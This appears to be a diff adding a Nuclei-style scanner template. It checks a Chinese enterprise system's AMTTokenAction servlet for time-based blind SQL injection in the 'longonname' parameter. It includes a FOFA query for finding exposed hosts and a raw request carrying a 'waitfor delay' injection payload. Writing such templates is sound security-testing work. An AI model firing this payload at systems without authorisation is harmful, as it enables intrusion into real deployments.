@@ -1,0 +1,35 @@
+id: qiyuanxitong-amttokenaction-sqli-time
+
+info:
+  name: ATM企源系统 AMTTokenAction longonname 时间盲注
+  author: Tjpan
+  severity: high
+  metadata:
+    fofa-query: body="/vmain/login.jsp" || body="com.velcro"
+  tags: sqli,time-based-blind,qiyuanxitong
+
+http:
+  - raw:
+      - |
+        POST /ServiceAction/com.velcro.internal.servlet.AMTTokenAction?action=phone&longonname=1dtvYdVz HTTP/1.1
+        Host: {{Hostname}}
+        X-Requested-With: XMLHttpRequest
+        User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/92.0.4512.0 Safari/537.36
+        Accept: text/html,application/xhtml+xml,application/xml;q=0.9,*/*;q=0.8
+        Cookie: JSESSIONID=aaaBAhQvyQdO75ezyRr_z
+        Connection: keep-alive
+
+      - |
+        POST /ServiceAction/com.velcro.internal.servlet.AMTTokenAction?action=phone&longonname=1dtvYdVz';%20waitfor%20delay%20'0:0:7'%20--%20 HTTP/1.1
+        Host: {{Hostname}}
+        X-Requested-With: XMLHttpRequest
+        User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/92.0.4512.0 Safari/537.36
+        Accept: text/html,application/xhtml+xml,application/xml;q=0.9,*/*;q=0.8
+        Cookie: JSESSIONID=aaaBAhQvyQdO75ezyRr_z
+        Connection: keep-alive
+
+    matchers:
+      - type: dsl
+        dsl:
+          - status_code_1==200 && status_code_2==200 && duration_1<=4 && duration_2>=6 && duration_2<=12
+        condition: and
